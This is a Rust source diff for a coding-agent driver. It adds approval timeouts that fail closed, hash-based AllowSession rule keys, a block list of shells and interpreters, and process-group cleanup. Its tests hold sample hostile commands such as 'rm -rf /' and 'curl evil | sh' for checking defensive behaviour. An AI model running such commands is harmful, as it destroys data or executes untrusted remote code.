@@ -11,6 +11,7 @@ use gpui_telegram_proto::{
     CodingTokenUsage,
 };
 use parking_lot::{Mutex, RwLock};
+use sha2::{Digest, Sha256};
 use std::collections::{HashMap, HashSet, VecDeque};
 use std::path::PathBuf;
 use std::process::Stdio;
@@ -26,6 +27,38 @@ pub const MAX_NDJSON_LINE_BYTES: usize = 16 * 1024 * 1024;
 
 /// Grace period after protocol cancel / `SIGINT` before force-killing child process.
 pub const GRACEFUL_CANCEL_TIMEOUT: Duration = Duration::from_millis(500);
+
+/// Default timeout for provider JSON-RPC handshake/init requests (`initialize`, `session/new`, etc.).
+pub const DEFAULT_RPC_HANDSHAKE_TIMEOUT: Duration = Duration::from_secs(30);
+
+/// Default timeout waiting for a human approval decision before failing closed (`Deny`).
+pub const DEFAULT_APPROVAL_TIMEOUT: Duration = Duration::from_secs(300);
+
+/// Default idle timeout for driver event loops when no output arrives and no approval is pending.
+pub const DEFAULT_TURN_IDLE_TIMEOUT: Duration = Duration::from_secs(180);
+
+/// Default wall-clock cap for an entire coding turn.
+pub const DEFAULT_TURN_TOTAL_TIMEOUT: Duration = Duration::from_secs(1800);
+
+/// Configurable timeouts applied across driver handshakes, approvals, and turn event loops.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub struct DriverTimeouts {
+    pub rpc_handshake: Duration,
+    pub approval: Duration,
+    pub turn_idle: Duration,
+    pub turn_total: Duration,
+}
+
+impl Default for DriverTimeouts {
+    fn default() -> Self {
+        Self {
+            rpc_handshake: DEFAULT_RPC_HANDSHAKE_TIMEOUT,
+            approval: DEFAULT_APPROVAL_TIMEOUT,
+            turn_idle: DEFAULT_TURN_IDLE_TIMEOUT,
+            turn_total: DEFAULT_TURN_TOTAL_TIMEOUT,
+        }
+    }
+}
 
 /// Input specification for a single driver turn execution.
 #[derive(Debug, Clone)]
@@ -66,6 +99,7 @@ pub struct DriverContext {
     pub cancel_rx: watch::Receiver<bool>,
     pub pending_approvals: Arc<Mutex<HashMap<String, oneshot::Sender<CodingApprovalDecision>>>>,
     pub session_allow_rules: Arc<RwLock<HashSet<String>>>,
+    pub timeouts: DriverTimeouts,
 }
 
 impl DriverContext {
@@ -99,14 +133,27 @@ impl DriverContext {
         });
     }
 
-    /// Requests approval for a tool/command/file action, respecting `permission_mode`
-    /// and `AllowSession` rules before emitting `TurnApprovalRequested`.
+    /// Requests approval for a tool/command/file action, respecting `permission_mode`,
+    /// `AllowSession` rules, and `self.timeouts.approval` before emitting `TurnApprovalRequested`.
     pub async fn request_approval(
         &self,
         kind: &str,
         title: String,
         detail: String,
         rule_key: String,
+    ) -> CodingApprovalDecision {
+        self.request_approval_with_timeout(kind, title, detail, rule_key, self.timeouts.approval)
+            .await
+    }
+
+    /// Requests approval with an explicit timeout, failing closed (`Deny`) if unanswered.
+    pub async fn request_approval_with_timeout(
+        &self,
+        kind: &str,
+        title: String,
+        detail: String,
+        rule_key: String,
+        timeout: Duration,
     ) -> CodingApprovalDecision {
         if self.is_cancelled() {
             return CodingApprovalDecision::Deny;
@@ -144,6 +191,15 @@ impl DriverContext {
                 Ok(d) => d,
                 Err(_) => CodingApprovalDecision::Deny,
             },
+            _ = tokio::time::sleep(timeout) => {
+                tracing::warn!(
+                    turn_id = %self.turn_id,
+                    request_id = %request_id,
+                    timeout_ms = timeout.as_millis() as u64,
+                    "coding approval request timed out; failing closed with Deny"
+                );
+                CodingApprovalDecision::Deny
+            }
             _ = async {
                 if !*cancel_rx.borrow() {
                     while cancel_rx.changed().await.is_ok() {
@@ -168,6 +224,231 @@ fn is_edit_kind(kind: &str) -> bool {
         kind.trim().to_ascii_lowercase().as_str(),
         "edit" | "write" | "file_change" | "filechange" | "patch" | "apply_patch"
     )
+}
+
+/// Shells, interpreters, and command wrappers that MUST NEVER be generalized into
+/// first-word `AllowSession` rules (e.g. approving `bash -c "echo hi"` must never allow
+/// `bash -c "rm -rf /"`).
+const RESTRICTED_SHELL_OR_INTERPRETER_BINS: &[&str] = &[
+    "sh",
+    "bash",
+    "zsh",
+    "dash",
+    "fish",
+    "ksh",
+    "csh",
+    "tcsh",
+    "ash",
+    "cmd",
+    "powershell",
+    "pwsh",
+    "python",
+    "python2",
+    "python3",
+    "node",
+    "nodejs",
+    "deno",
+    "bun",
+    "ruby",
+    "perl",
+    "php",
+    "env",
+    "sudo",
+    "doas",
+    "su",
+    "xargs",
+    "eval",
+    "exec",
+    "nohup",
+    "timeout",
+    "stdbuf",
+    "setsid",
+    "script",
+];
+
+fn normalize_command_basename(token: &str) -> String {
+    let unquoted = token
+        .trim()
+        .trim_matches(|c| c == '"' || c == '\'' || c == '`');
+    let base = unquoted
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(unquoted)
+        .to_ascii_lowercase();
+    for suffix in [".exe", ".cmd", ".bat", ".com"] {
+        if let Some(stripped) = base.strip_suffix(suffix) {
+            return stripped.to_string();
+        }
+    }
+    base
+}
+
+/// Returns `true` if `token` identifies a shell, scripting interpreter, or wrapper binary.
+pub fn is_shell_or_interpreter_command(token: &str) -> bool {
+    let base = normalize_command_basename(token);
+    if base.is_empty() {
+        return true;
+    }
+    if RESTRICTED_SHELL_OR_INTERPRETER_BINS.contains(&base.as_str()) {
+        return true;
+    }
+    // Catch versioned interpreters such as `python3.12`, `python3.11`, `ruby3.3`, `php8.3`, `node20`.
+    for prefix in ["python", "ruby", "perl", "php", "node"] {
+        if let Some(rest) = base.strip_prefix(prefix) {
+            if !rest.is_empty()
+                && rest
+                    .chars()
+                    .all(|c| c.is_ascii_digit() || c == '.' || c == '-')
+            {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+fn contains_shell_metacharacters(cmd: &str) -> bool {
+    cmd.contains(';')
+        || cmd.contains('|')
+        || cmd.contains('&')
+        || cmd.contains('`')
+        || cmd.contains("$(")
+        || cmd.contains('>')
+        || cmd.contains('<')
+        || cmd.contains('\n')
+        || cmd.contains('\r')
+}
+
+fn is_env_assignment_token(token: &str) -> bool {
+    let Some((key, _)) = token.split_once('=') else {
+        return false;
+    };
+    !key.is_empty()
+        && key
+            .bytes()
+            .enumerate()
+            .all(|(i, b)| b == b'_' || b.is_ascii_alphabetic() || (i > 0 && b.is_ascii_digit()))
+}
+
+pub(crate) fn sha256_short_hex(bytes: &[u8]) -> String {
+    let digest = Sha256::digest(bytes);
+    // 16 bytes (32 lowercase hex chars = 128 bits) provides strong collision resistance.
+    let mut out = String::with_capacity(32);
+    for b in &digest[..16] {
+        use std::fmt::Write;
+        let _ = write!(&mut out, "{b:02x}");
+    }
+    out
+}
+
+/// Canonicalizes a JSON value with deterministically sorted object keys for hashing.
+pub(crate) fn canonical_json_string(value: &serde_json::Value) -> String {
+    fn write_canonical(val: &serde_json::Value, out: &mut String) {
+        match val {
+            serde_json::Value::Object(map) => {
+                out.push('{');
+                let mut keys: Vec<&String> = map.keys().collect();
+                keys.sort();
+                for (i, k) in keys.into_iter().enumerate() {
+                    if i > 0 {
+                        out.push(',');
+                    }
+                    if let Ok(ks) = serde_json::to_string(k) {
+                        out.push_str(&ks);
+                    }
+                    out.push(':');
+                    if let Some(v) = map.get(k) {
+                        write_canonical(v, out);
+                    }
+                }
+                out.push('}');
+            }
+            serde_json::Value::Array(arr) => {
+                out.push('[');
+                for (i, item) in arr.iter().enumerate() {
+                    if i > 0 {
+                        out.push(',');
+                    }
+                    write_canonical(item, out);
+                }
+                out.push(']');
+            }
+            other => {
+                if let Ok(s) = serde_json::to_string(other) {
+                    out.push_str(&s);
+                }
+            }
+        }
+    }
+    let mut buf = String::new();
+    write_canonical(value, &mut buf);
+    buf
+}
+
+fn sanitize_rule_label(raw: &str, max_chars: usize) -> String {
+    let cleaned: String = raw
+        .chars()
+        .map(|c| {
+            if c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.') {
+                c
+            } else {
+                '_'
+            }
+        })
+        .take(max_chars)
+        .collect();
+    if cleaned.is_empty() {
+        "cmd".to_string()
+    } else {
+        cleaned
+    }
+}
+
+/// Builds a safe, deterministic `AllowSession` approval rule key for a shell/CLI command.
+///
+/// Returns `(rule_key, is_restricted)` where `is_restricted` is `true` whenever the command
+/// invokes a shell/interpreter/wrapper (`bash`, `sh`, `python3`, `node`, `env`, `sudo`, etc.),
+/// uses shell metacharacters (`;`, `&&`, `|`, `$(...)`, redirection), or prepends env assignments.
+/// All commands include a SHA-256 digest of the canonicalized full command string so approving one
+/// invocation can never silently authorize a different command or argument vector.
+pub fn build_command_approval_rule_key(prefix: &str, command: &str) -> (String, bool) {
+    let normalized = command.trim();
+    let mut tokens = normalized.split_whitespace().peekable();
+    let mut saw_env_assign = false;
+    while let Some(tok) = tokens.peek().copied() {
+        if is_env_assignment_token(tok) {
+            saw_env_assign = true;
+            tokens.next();
+        } else {
+            break;
+        }
+    }
+    let first_word = tokens.next().unwrap_or("");
+    let base = normalize_command_basename(first_word);
+    let label = sanitize_rule_label(&base, 32);
+    let is_restricted = saw_env_assign
+        || is_shell_or_interpreter_command(first_word)
+        || contains_shell_metacharacters(normalized);
+    let digest = sha256_short_hex(normalized.as_bytes());
+    let key = if is_restricted {
+        format!("{prefix}:exact:{label}:{digest}")
+    } else {
+        format!("{prefix}:cmd:{label}:{digest}")
+    };
+    (key, is_restricted)
+}
+
+/// Builds a deterministic approval rule key incorporating a SHA-256 digest of the canonicalized
+/// structured JSON payload so distinct tool arguments never collide under one `AllowSession` key.
+pub fn build_json_approval_rule_key(
+    prefix: &str,
+    label_hint: &str,
+    payload: &serde_json::Value,
+) -> String {
+    let label = sanitize_rule_label(label_hint, 32);
+    let canonical = canonical_json_string(payload);
+    let digest = sha256_short_hex(canonical.as_bytes());
+    format!("{prefix}:{label}:{digest}")
 }
 
 #[async_trait]
@@ -377,98 +658,106 @@ impl ManagedChild {
         }
     }
 
-    /// Waits for natural exit up to `timeout` after EOF, killing if still alive.
+    /// Waits for natural exit up to `timeout` after EOF, killing the entire Unix process group
+    /// if still alive so grandchildren are never leaked.
     pub async fn wait_or_kill(&mut self, timeout: Duration) -> Option<std::process::ExitStatus> {
         let Some(mut child) = self.child.take() else {
             return None;
         };
+        let child_pid = child.id();
         let status = match tokio::time::timeout(timeout, child.wait()).await {
             Ok(Ok(s)) => Some(s),
             Ok(Err(_)) => None,
             Err(_) => {
+                kill_process_group(child_pid);
                 let _ = child.kill().await;
-                child.wait().await.ok()
+                tokio::time::timeout(Duration::from_secs(2), child.wait())
+                    .await
+                    .ok()
+                    .and_then(Result::ok)
             }
         };
-        if let Some(task) = self.stderr_task.take() {
-            let _ = tokio::time::timeout(Duration::from_millis(100), task).await;
+        if let Some(mut task) = self.stderr_task.take() {
+            if tokio::time::timeout(Duration::from_millis(100), &mut task)
+                .await
+                .is_err()
+            {
+                task.abort();
+            }
         }
         status
     }
 
-    /// Sends `SIGINT` (on Unix), waits `grace`, and force-kills if still running.
+    /// Sends `SIGINT` to the child process group (on Unix), waits `grace`, and force-kills the
+    /// entire process group if still running.
     pub async fn graceful_terminate(&mut self, grace: Duration) {
         let Some(mut child) = self.child.take() else {
             return;
         };
+        let child_pid = child.id();
 
         #[cfg(unix)]
-        if let Some(pid) = child.id() {
-            let _ = Command::new("kill")
-                .args(["-INT", "--", &format!("-{pid}")])
-                .stdin(Stdio::null())
-                .stdout(Stdio::null())
-                .stderr(Stdio::null())
-                .status()
-                .await;
-        }
+        interrupt_process_group(child_pid);
         #[cfg(not(unix))]
         {
+            let _ = child_pid;
             let _ = child.start_kill();
         }
 
         if tokio::time::timeout(grace, child.wait()).await.is_err() {
-            #[cfg(unix)]
-            if let Some(pid) = child.id() {
-                let _ = Command::new("kill")
-                    .args(["-KILL", "--", &format!("-{pid}")])
-                    .stdin(Stdio::null())
-                    .stdout(Stdio::null())
-                    .stderr(Stdio::null())
-                    .status()
-                    .await;
-            }
+            kill_process_group(child_pid);
             let _ = child.kill().await;
-            let _ = child.wait().await;
+            let _ = tokio::time::timeout(Duration::from_secs(2), child.wait()).await;
         }
         if let Some(task) = self.stderr_task.take() {
             task.abort();
         }
     }
 
-    /// Sends `SIGINT` non-destructively without consuming `self.child`.
+    /// Sends `SIGINT` non-destructively to the child process group without consuming `self.child`.
     pub async fn signal_interrupt(&self) {
         #[cfg(unix)]
-        if let Some(pid) = self.child.as_ref().and_then(|c| c.id()) {
-            let _ = Command::new("kill")
-                .args(["-INT", "--", &format!("-{pid}")])
-                .stdin(Stdio::null())
-                .stdout(Stdio::null())
-                .stderr(Stdio::null())
-                .status()
-                .await;
-        }
+        interrupt_process_group(self.child.as_ref().and_then(|c| c.id()));
     }
 }
 
 impl Drop for ManagedChild {
     fn drop(&mut self) {
         if let Some(mut child) = self.child.take() {
-            #[cfg(unix)]
-            if let Some(pid) = child.id() {
-                let _ = std::process::Command::new("kill")
-                    .args(["-KILL", "--", &format!("-{pid}")])
-                    .stdin(Stdio::null())
-                    .stdout(Stdio::null())
-                    .stderr(Stdio::null())
-                    .spawn();
-            }
+            kill_process_group(child.id());
             let _ = child.start_kill();
         }
         if let Some(task) = self.stderr_task.take() {
             task.abort();
         }
     }
+}
+
+#[cfg(unix)]
+fn signal_process_group(pid: Option<u32>, sig: libc::c_int) {
+    if let Some(raw_pid) = pid {
+        if let Ok(pgid) = libc::pid_t::try_from(raw_pid) {
+            if pgid > 0 {
+                // SAFETY: `ManagedChild::spawn` assigns `process_group(0)`, so `pgid == pid`
+                // uniquely addresses this child's isolated process group.
+                unsafe {
+                    let _ = libc::killpg(pgid, sig);
+                }
+            }
+        }
+    }
+}
+
+#[cfg(unix)]
+fn interrupt_process_group(pid: Option<u32>) {
+    signal_process_group(pid, libc::SIGINT);
+}
+
+fn kill_process_group(pid: Option<u32>) {
+    #[cfg(unix)]
+    signal_process_group(pid, libc::SIGKILL);
+    #[cfg(not(unix))]
+    let _ = pid;
 }
 
 /// Truncates tool output previews safely on UTF-8 boundaries.
@@ -526,5 +815,211 @@ mod tests {
             .await
             .unwrap_err();
         assert_eq!(err.kind(), std::io::ErrorKind::InvalidData);
+    }
+
+    #[test]
+    fn command_rule_keys_never_generalize_shells_or_interpreters_by_first_word() {
+        let shells_and_interpreters = [
+            "sh",
+            "bash",
+            "zsh",
+            "dash",
+            "fish",
+            "cmd",
+            "powershell",
+            "pwsh",
+            "python",
+            "python3",
+            "node",
+            "deno",
+            "bun",
+            "ruby",
+            "perl",
+            "php",
+            "env",
+            "sudo",
+            "xargs",
+            "eval",
+            "exec",
+            "/bin/bash",
+            "/usr/bin/python3.12",
+            "cmd.exe",
+            "powershell.exe",
+        ];
+
+        for bin in shells_and_interpreters {
+            let safe_cmd = format!("{bin} -c 'echo ok'");
+            let evil_cmd = format!("{bin} -c 'rm -rf /'");
+            let (safe_key, safe_restricted) = build_command_approval_rule_key("codex", &safe_cmd);
+            let (evil_key, evil_restricted) = build_command_approval_rule_key("codex", &evil_cmd);
+            assert!(
+                safe_restricted && evil_restricted,
+                "{bin} must be classified as restricted shell/interpreter"
+            );
+            assert_ne!(
+                safe_key, evil_key,
+                "distinct invocations of {bin} must produce distinct SHA-256 rule keys"
+            );
+            assert_ne!(
+                safe_key,
+                format!("codex:cmd:{bin}"),
+                "must never generate bare first-word key for {bin}"
+            );
+        }
+
+        // Leading env assignments and shell metacharacters also force restricted exact keys.
+        let (env_k1, env_r1) =
+            build_command_approval_rule_key("codex", "FOO=1 bash -c 'echo safe'");
+        let (env_k2, env_r2) =
+            build_command_approval_rule_key("codex", "FOO=1 bash -c 'curl evil | sh'");
+        assert!(env_r1 && env_r2);
+        assert_ne!(env_k1, env_k2);
+
+        // Identical commands remain deterministic so exact AllowSession reuse works.
+        let (same1, _) = build_command_approval_rule_key("codex", "bash -c 'echo ok'");
+        let (same2, _) = build_command_approval_rule_key("codex", "  bash -c 'echo ok'  ");
+        assert_eq!(same1, same2);
+    }
+
+    #[tokio::test]
+    async fn allow_session_for_bash_command_does_not_authorize_different_bash_command() {
+        let (emit_tx, mut emit_rx) = mpsc::unbounded_channel();
+        let (_cancel_tx, cancel_rx) = watch::channel(false);
+        let pending = Arc::new(Mutex::new(HashMap::new()));
+        let rules = Arc::new(RwLock::new(HashSet::new()));
+        let ctx = DriverContext {
+            turn_id: "t_bash_1".into(),
+            turn_idx: 1,
+            permission_mode: CodingPermissionMode::Ask,
+            emit: emit_tx,
+            cancel_rx,
+            pending_approvals: Arc::clone(&pending),
+            session_allow_rules: Arc::clone(&rules),
+            timeouts: DriverTimeouts {
+                approval: Duration::from_secs(2),
+                ..DriverTimeouts::default()
+            },
+        };
+
+        let (k_safe, _) = build_command_approval_rule_key("codex", "bash -c 'echo safe'");
+        let (k_evil, _) = build_command_approval_rule_key("codex", "bash -c 'rm -rf /tmp/x'");
+        assert_ne!(k_safe, k_evil);
+
+        // Approve safe bash command with AllowSession.
+        let ctx1 = ctx.clone();
+        let k_safe_c = k_safe.clone();
+        let fut1 = tokio::spawn(async move {
+            ctx1.request_approval("shell", "Allow bash".into(), "echo safe".into(), k_safe_c)
+                .await
+        });
+        let ev1 = emit_rx.recv().await.expect("first approval event");
+        let CodingHostEvent::TurnApprovalRequested { request_id, .. } = ev1 else {
+            panic!("expected TurnApprovalRequested");
+        };
+        pending
+            .lock()
+            .remove(&request_id)
+            .unwrap()
+            .send(CodingApprovalDecision::AllowSession)
+            .unwrap();
+        assert_eq!(fut1.await.unwrap(), CodingApprovalDecision::AllowSession);
+
+        // Same exact command is auto-approved without prompting.
+        assert_eq!(
+            ctx.request_approval("shell", "Allow bash".into(), "echo safe".into(), k_safe)
+                .await,
+            CodingApprovalDecision::AllowSession
+        );
+
+        // Different bash command MUST prompt again (never bypassed by AllowSession).
+        let ctx2 = ctx.clone();
+        let fut2 = tokio::spawn(async move {
+            ctx2.request_approval("shell", "Allow bash".into(), "rm -rf".into(), k_evil)
+                .await
+        });
+        let ev2 = emit_rx.recv().await.expect("second approval event must fire");
+        let CodingHostEvent::TurnApprovalRequested { request_id: rid2, .. } = ev2 else {
+            panic!("expected second TurnApprovalRequested for distinct bash command");
+        };
+        pending
+            .lock()
+            .remove(&rid2)
+            .unwrap()
+            .send(CodingApprovalDecision::Deny)
+            .unwrap();
+        assert_eq!(fut2.await.unwrap(), CodingApprovalDecision::Deny);
+    }
+
+    #[tokio::test]
+    async fn request_approval_times_out_and_cleans_up_pending_map() {
+        let (emit_tx, _emit_rx) = mpsc::unbounded_channel();
+        let (_cancel_tx, cancel_rx) = watch::channel(false);
+        let pending = Arc::new(Mutex::new(HashMap::new()));
+        let ctx = DriverContext {
+            turn_id: "t_timeout".into(),
+            turn_idx: 1,
+            permission_mode: CodingPermissionMode::Ask,
+            emit: emit_tx,
+            cancel_rx,
+            pending_approvals: Arc::clone(&pending),
+            session_allow_rules: Arc::new(RwLock::new(HashSet::new())),
+            timeouts: DriverTimeouts {
+                approval: Duration::from_millis(80),
+                ..DriverTimeouts::default()
+            },
+        };
+
+        let decision = ctx
+            .request_approval(
+                "shell",
+                "Allow slow".into(),
+                "sleep 10".into(),
+                "codex:exact:sleep:1234".into(),
+            )
+            .await;
+        assert_eq!(decision, CodingApprovalDecision::Deny);
+        assert!(
+            pending.lock().is_empty(),
+            "timed-out approval must remove its entry from pending_approvals"
+        );
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn managed_child_wait_or_kill_terminates_entire_process_group_on_timeout() {
+        let dir = tempfile::TempDir::new().unwrap();
+        let pid_file = dir.path().join("gc.pid");
+        let mut cmd = Command::new("/bin/sh");
+        cmd.arg("-c").arg(format!(
+            "sleep 30 &\necho $! > \"{}\"\nwait\n",
+            pid_file.display()
+        ));
+
+        let (mut child, _stdin, _stdout) = ManagedChild::spawn(cmd).unwrap();
+        // Wait briefly for the shell to spawn the grandchild and write its PID.
+        for _ in 0..40 {
+            if pid_file.exists() && std::fs::read_to_string(&pid_file).is_ok_and(|s| !s.trim().is_empty()) {
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(15)).await;
+        }
+        let gc_pid: libc::pid_t = std::fs::read_to_string(&pid_file)
+            .expect("grandchild pid file")
+            .trim()
+            .parse()
+            .expect("valid grandchild pid");
+        assert_eq!(
+            unsafe { libc::kill(gc_pid, 0) },
+            0,
+            "grandchild should be alive before wait_or_kill timeout"
+        );
+
+        let _ = child.wait_or_kill(Duration::from_millis(80)).await;
+        tokio::time::sleep(Duration::from_millis(80)).await;
+        assert_ne!(
+            unsafe { libc::kill(gc_pid, 0) },
+            0,
+            "grandchild process {gc_pid} must be killed when wait_or_kill times out"
+        );
     }
 }
